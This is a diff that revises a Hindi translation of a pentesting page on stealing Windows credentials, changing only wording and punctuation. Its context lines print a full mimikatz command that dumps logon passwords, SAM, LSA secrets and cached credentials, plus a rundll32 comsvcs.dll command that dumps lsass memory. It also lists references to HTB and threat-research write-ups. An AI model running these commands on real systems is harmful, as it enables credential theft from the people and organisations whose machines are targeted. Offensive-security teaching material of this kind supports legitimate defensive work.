@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**जानें कि Mimikatz और क्या कर सकता है** [**इस पेज पर**](credentials-mimikatz.md).
+**जानें कि Mimikatz और क्या-क्या कर सकता है** [**इस पेज पर**](credentials-mimikatz.md)।
 
 ### Invoke-Mimikatz
 
@@ -94,7 +94,7 @@ lsass प्रक्रिया का डंप लेने के लिए
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-[**lssasy**](https://github.com/Hackndo/lsassy) **के साथ आप इस प्रक्रिया को स्वचालित कर सकते हैं**.
+**आप इस प्रक्रिया को इसके साथ स्वचालित कर सकते हैं** [**lssasy**](https://github.com/Hackndo/lsassy)।
 
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**टास्क मैनेजर से lsass का डंप बनाना**
 
@@ -568,7 +568,7 @@ NCryptSignHash(...)
 - [2] [0xdf – HTB/VulnLab JobTwo: SMTP के ज़रिए Word VBA मैक्रो फ़िशिंग → hMailServer क्रेडेंशियल डिक्रिप्शन → SYSTEM तक पहुँचने के लिए Veeam CVE-2023-27532](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
 - [3] [Check Point Research – Ink Dragon के भीतर: एक गुप्त आक्रामक ऑपरेशन के रिले नेटवर्क और आंतरिक कार्यप्रणाली का खुलासा](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
 - [4] [Unit 42 – पासकी को पार करना: पासवर्ड-रहित प्रमाणीकरण में एक नया अटैक सरफेस](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
-- [5] [Chromium – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
+- [5] [क्रोमियम – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
 - [6] [Microsoft – `NCryptCreatePersistedKey` / CNG कुंजी संग्रहण](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
 - [7] [0xWord – Windows हैक करना: Microsoft सिस्टम और नेटवर्क पर हमले](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
 - [8] [Active Directory डेटा स्टोर वास्तव में कैसे काम करता है: NTDS.dit के भीतर (भाग 1)](https://blog.chrisse.se/?p=762)
